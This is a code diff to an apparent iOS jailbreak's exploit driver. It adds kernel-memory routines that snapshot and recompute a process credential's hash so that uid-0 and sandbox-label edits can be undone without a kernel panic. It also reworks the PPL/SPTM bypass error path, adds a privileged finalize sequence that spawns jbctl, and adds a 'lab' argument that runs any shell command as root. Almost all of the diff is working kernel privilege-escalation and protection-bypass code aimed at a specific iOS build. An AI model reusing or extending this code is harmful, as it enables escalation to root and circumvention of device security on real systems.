@@ -64,6 +64,81 @@ typedef NS_ENUM(NSInteger, JBErrorCode) {
     JBErrorCodeFailedDuplicateApps           = -14,
 };
 
+// Credential hash bookkeeping.
+//
+// On xnu-13432 (iOS 27.2, 24B119) every ucred sits in kauth_cred_table, an
+// SMR hash keyed by the credential's content. kauth_cred_free
+// (0xfffffff00a6cbcd4) recomputes that hash and panics with "Unable to find
+// item ... @smr.c:2829" if the entry is not in the bucket it names. The hash
+// function (0xfffffff00a6ca868) is Jenkins one-at-a-time over:
+//   ucred + 0x18, 0x60 bytes   cr_posix (uid, ruid, svuid, groups, rgid,
+//                              svgid, gmuid, cr_flags at ucred + 0x74)
+//   ucred + 0x80, 0x10 bytes   cr_audit
+//   label + 0x08, 0x18 bytes   the three MAC policy slots, only when
+//                              cr_flags bit 1 (CRF_MAC_ENFORCE) is set
+// elevatePrivileges edits six posix fields and label slot 1 in place, so the
+// credential must hold its original bytes again before its last reference
+// drops. The snapshot below records them and the restore proves the hash is
+// back to its first value.
+#define LAB_CRED_POSIX_OFFSET 0x18
+#define LAB_CRED_POSIX_SIZE   0x60
+#define LAB_CRED_FLAGS_OFFSET 0x74
+#define LAB_CRED_LABEL_OFFSET 0x78
+#define LAB_CRED_AUDIT_OFFSET 0x80
+#define LAB_CRED_AUDIT_SIZE   0x10
+#define LAB_LABEL_SLOTS_OFFSET 0x08
+#define LAB_LABEL_SLOTS_SIZE   0x18
+
+typedef struct {
+    BOOL valid;
+    uint64_t ucred;
+    uint64_t label;
+    uint8_t posix[LAB_CRED_POSIX_SIZE];
+    uint8_t audit[LAB_CRED_AUDIT_SIZE];
+    uint8_t slots[LAB_LABEL_SLOTS_SIZE];
+    uint32_t hash;
+} LabCredSnapshot;
+
+static LabCredSnapshot gLabCredSnapshot;
+extern char **environ;
+
+static uint32_t LabJenkinsUpdate(const uint8_t *bytes, size_t size, uint32_t hash)
+{
+    for (size_t i = 0; i < size; i++) {
+        hash += bytes[i];
+        hash += hash << 10;
+        hash ^= hash >> 6;
+    }
+    return hash;
+}
+
+static BOOL LabCredLayoutKnown(void)
+{
+    return koffsetof(ucred, uid) == LAB_CRED_POSIX_OFFSET &&
+        koffsetof(ucred, label) == LAB_CRED_LABEL_OFFSET;
+}
+
+static BOOL LabCredCapture(uint64_t ucred, LabCredSnapshot *out)
+{
+    memset(out, 0, sizeof(*out));
+    if (!ucred || !LabCredLayoutKnown()) return NO;
+    out->ucred = ucred;
+    out->label = kread_ptr(ucred + LAB_CRED_LABEL_OFFSET);
+    if (kreadbuf(ucred + LAB_CRED_POSIX_OFFSET, out->posix, sizeof(out->posix)) != 0 ||
+        kreadbuf(ucred + LAB_CRED_AUDIT_OFFSET, out->audit, sizeof(out->audit)) != 0) return NO;
+    if (out->label &&
+        kreadbuf(out->label + LAB_LABEL_SLOTS_OFFSET, out->slots, sizeof(out->slots)) != 0) return NO;
+    uint32_t hash = LabJenkinsUpdate(out->posix, sizeof(out->posix), 0);
+    hash = LabJenkinsUpdate(out->audit, sizeof(out->audit), hash);
+    uint8_t flags = out->posix[LAB_CRED_FLAGS_OFFSET - LAB_CRED_POSIX_OFFSET];
+    if ((flags & 2) && out->label) {
+        hash = LabJenkinsUpdate(out->slots, sizeof(out->slots), hash);
+    }
+    out->hash = hash;
+    out->valid = YES;
+    return YES;
+}
+
 @implementation DOJailbreaker
 
 - (NSError *)gatherSystemInformation
@@ -217,11 +292,15 @@ typedef NS_ENUM(NSInteger, JBErrorCode) {
 
         if ([pplBypass load] != 0) {[pacBypass cleanup]; [kernelExploit cleanup]; return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedLoadingExploit userInfo:@{NSLocalizedDescriptionKey:[NSString stringWithFormat:@"Failed to load PPL bypass: %s", dlerror()]}];};
         if ([pplBypass run] != 0) {
-            // Restore IOSurface range lists before the kernel exploit goes
-            // away, or freeing a patched descriptor panics on app exit.
+            // The physical mappings made so far point their IOMemoryDescriptor
+            // range lists at buffers inside this app. If they stay that way,
+            // the kernel frees one of those buffers as a 16-byte kalloc element
+            // when the app exits and panics (zalloc.c:1146, or a data abort on
+            // the same path). Put the real range lists back while the kernel
+            // exploit can still write.
             IOSurface_map_cleanup();
             [pacBypass cleanup]; [kernelExploit cleanup];
-            return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedExploitation userInfo:@{NSLocalizedDescriptionKey:@"Failed to bypass PPL"}];
+            return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedExploitation userInfo:@{NSLocalizedDescriptionKey:[DOEnvironmentManager sharedManager].isSPTM ? @"The SPTM bypass did not land this time. Reboot the phone and try again." : @"Failed to bypass PPL"}];
         }
         // At this point we presume the PPL bypass gave us unrestricted phys write primitives
     }
@@ -260,7 +339,23 @@ typedef NS_ENUM(NSInteger, JBErrorCode) {
 {
     uint64_t proc = proc_self();
     uint64_t ucred = proc_ucred(proc);
-    
+
+    // Record the hashed bytes before the first in-place edit.
+    if (!gLabCredSnapshot.valid) {
+        if (LabCredCapture(ucred, &gLabCredSnapshot)) {
+            uint64_t slot1 = 0;
+            memcpy(&slot1, gLabCredSnapshot.slots + 8, sizeof(slot1));
+            printf("CRED_SNAPSHOT ucred=%#llx label=%#llx flags=%#x mac_enforce=%d slot1=%#llx hash=%#x\n",
+                   gLabCredSnapshot.ucred, gLabCredSnapshot.label,
+                   gLabCredSnapshot.posix[LAB_CRED_FLAGS_OFFSET - LAB_CRED_POSIX_OFFSET],
+                   (gLabCredSnapshot.posix[LAB_CRED_FLAGS_OFFSET - LAB_CRED_POSIX_OFFSET] & 2) != 0,
+                   slot1, gLabCredSnapshot.hash);
+        }
+        else {
+            printf("CRED_SNAPSHOT unavailable ucred=%#llx layout_known=%d\n", ucred, LabCredLayoutKnown());
+        }
+    }
+
     // Get uid 0
     kwrite32(proc + koffsetof(proc, svuid), 0);
     kwrite32(ucred + koffsetof(ucred, svuid), 0);
@@ -558,6 +653,55 @@ void *boomerang_server(struct boomerang_info *info)
 
 - (NSError *)cleanUpPostExploitation
 {
+    if (gLabCredSnapshot.valid) {
+        // Put back every hashed byte this app changed, on the credential it
+        // changed. Write only what differs, then prove the kernel's hash of
+        // the credential equals the value it was inserted with.
+        LabCredSnapshot *snap = &gLabCredSnapshot;
+        uint64_t current = proc_ucred(proc_self());
+        if (current != snap->ucred) {
+            printf("CRED_RESTORE note: proc credential changed %#llx -> %#llx, restoring the edited one\n",
+                   snap->ucred, current);
+        }
+        LabCredSnapshot now;
+        if (!LabCredCapture(snap->ucred, &now)) {
+            return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedGetRoot userInfo:@{NSLocalizedDescriptionKey:@"Failed to read the credential for restore"}];
+        }
+        unsigned posixWrites = 0, slotWrites = 0;
+        for (size_t off = 0; off < LAB_CRED_POSIX_SIZE; off += 4) {
+            if (memcmp(now.posix + off, snap->posix + off, 4) != 0) {
+                uint32_t value = 0;
+                memcpy(&value, snap->posix + off, sizeof(value));
+                kwrite32(snap->ucred + LAB_CRED_POSIX_OFFSET + off, value);
+                posixWrites++;
+            }
+        }
+        if (snap->label && now.label == snap->label) {
+            for (size_t off = 0; off < LAB_LABEL_SLOTS_SIZE; off += 8) {
+                if (memcmp(now.slots + off, snap->slots + off, 8) != 0) {
+                    uint64_t value = 0;
+                    memcpy(&value, snap->slots + off, sizeof(value));
+                    kwrite64(snap->label + LAB_LABEL_SLOTS_OFFSET + off, value);
+                    slotWrites++;
+                }
+            }
+        }
+        LabCredSnapshot after;
+        BOOL read = LabCredCapture(snap->ucred, &after);
+        BOOL same = read && after.label == snap->label &&
+            memcmp(after.posix, snap->posix, sizeof(after.posix)) == 0 &&
+            memcmp(after.audit, snap->audit, sizeof(after.audit)) == 0 &&
+            memcmp(after.slots, snap->slots, sizeof(after.slots)) == 0 &&
+            after.hash == snap->hash;
+        printf("CRED_RESTORE ucred=%#llx posix_writes=%u slot_writes=%u hash_before_restore=%#x hash_after=%#x hash_original=%#x %s\n",
+               snap->ucred, posixWrites, slotWrites, now.hash, read ? after.hash : 0, snap->hash,
+               same ? "MATCH" : "MISMATCH");
+        if (!same) {
+            return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedGetRoot userInfo:@{NSLocalizedDescriptionKey:@"Credential hash did not return to its original value"}];
+        }
+        return nil;
+    }
+
     if (@available(iOS 17.0, *)) {
         uint64_t proc = proc_self();
         uint64_t ucred = proc_ucred(proc);
@@ -637,7 +781,10 @@ void *boomerang_server(struct boomerang_info *info)
     }
     
     *errOut = [[DOEnvironmentManager sharedManager] prepareBootstrap];
-    if (*errOut) return;
+    if (*errOut) {
+        [self cleanUpPostExploitation];
+        return;
+    }
     setenv("PATH", "/sbin:/bin:/usr/sbin:/usr/bin:/var/jb/sbin:/var/jb/bin:/var/jb/usr/sbin:/var/jb/usr/bin", 1);
     setenv("TERM", "xterm-256color", 1);
 
@@ -727,7 +874,72 @@ void *boomerang_server(struct boomerang_info *info)
 - (void)finalize
 {
     [[DOUIManager sharedInstance] sendLog:DOLocalizedString(@"Rebooting Userspace") debug:NO];
-    [[DOEnvironmentManager sharedManager] rebootUserspace];
+    if (!gLabCredSnapshot.valid) {
+        [[DOEnvironmentManager sharedManager] rebootUserspace];
+        return;
+    }
+
+    // The stock path asks the jailbreak server for root and for the sandbox
+    // label, and the server decides from the caller's audit token. This
+    // kernel no longer keeps that token where the server patches it
+    // (proc_ro.task_tokens is 0 from 26.5 on), so the request is refused and
+    // jbctl is never started. Instead: raise this process's own credential
+    // again, start jbctl parked on a pipe, put every hashed credential byte
+    // back, and only then let jbctl reboot userspace. jbctl gets its own
+    // credential at exec, so nothing edited in place is ever freed.
+    NSError *error = [self elevatePrivileges];
+    if (error) {
+        printf("FINALIZE elevate failed: %s\n", error.description.UTF8String);
+        [self cleanUpPostExploitation];
+        return;
+    }
+
+    NSArray<NSString *> *labArguments = NSProcessInfo.processInfo.arguments;
+    NSUInteger labPreIndex = [labArguments indexOfObject:@"--lab-pre-reboot-exec"];
+    if (labPreIndex != NSNotFound && labPreIndex + 1 < labArguments.count) {
+        // Lab only: one root shell command inside the bootstrap, run while
+        // this process is still elevated and before userspace restarts.
+        setenv("DEBIAN_FRONTEND", "noninteractive", 1);
+        int labStatus = exec_cmd_trusted(JBROOT_PATH("/bin/sh"), "-c", labArguments[labPreIndex + 1].UTF8String, NULL);
+        printf("LAB_PRE_REBOOT_EXEC status=%d\n", labStatus);
+        fflush(stdout);
+    }
+
+    int waitPipe[2] = { -1, -1 };
+    if (pipe(waitPipe) != 0) {
+        printf("FINALIZE pipe failed errno=%d\n", errno);
+        [self cleanUpPostExploitation];
+        return;
+    }
+    const char *jbctlPath = JBROOT_PATH("/basebin/jbctl");
+    char *const argv[] = { (char *)jbctlPath, "reboot_userspace", "--waitfor", "3", NULL };
+    posix_spawn_file_actions_t actions;
+    posix_spawn_file_actions_init(&actions);
+    posix_spawn_file_actions_adddup2(&actions, waitPipe[0], 3);
+    pid_t pid = 0;
+    int spawnResult = posix_spawn(&pid, jbctlPath, &actions, NULL, argv, environ);
+    posix_spawn_file_actions_destroy(&actions);
+    printf("FINALIZE spawn jbctl result=%d pid=%d uid=%d\n", spawnResult, pid, getuid());
+
+    error = [self cleanUpPostExploitation];
+    if (spawnResult != 0 || error) {
+        printf("FINALIZE not rebooting: spawn=%d restore=%s\n", spawnResult,
+               error ? error.localizedDescription.UTF8String : "ok");
+        if (spawnResult == 0) kill(pid, SIGKILL);
+        close(waitPipe[0]);
+        close(waitPipe[1]);
+        return;
+    }
+
+    printf("FINALIZE credential restored, releasing jbctl\n");
+    fflush(stdout);
+    char go = 'w';
+    write(waitPipe[1], &go, sizeof(go));
+    close(waitPipe[0]);
+    close(waitPipe[1]);
+    int status = 0;
+    waitpid(pid, &status, 0);
+    printf("FINALIZE jbctl exited status=%#x\n", status);
 }
 
 - (IOSurfaceRef)allocatePurpleGfxMemWithSize:(size_t)size
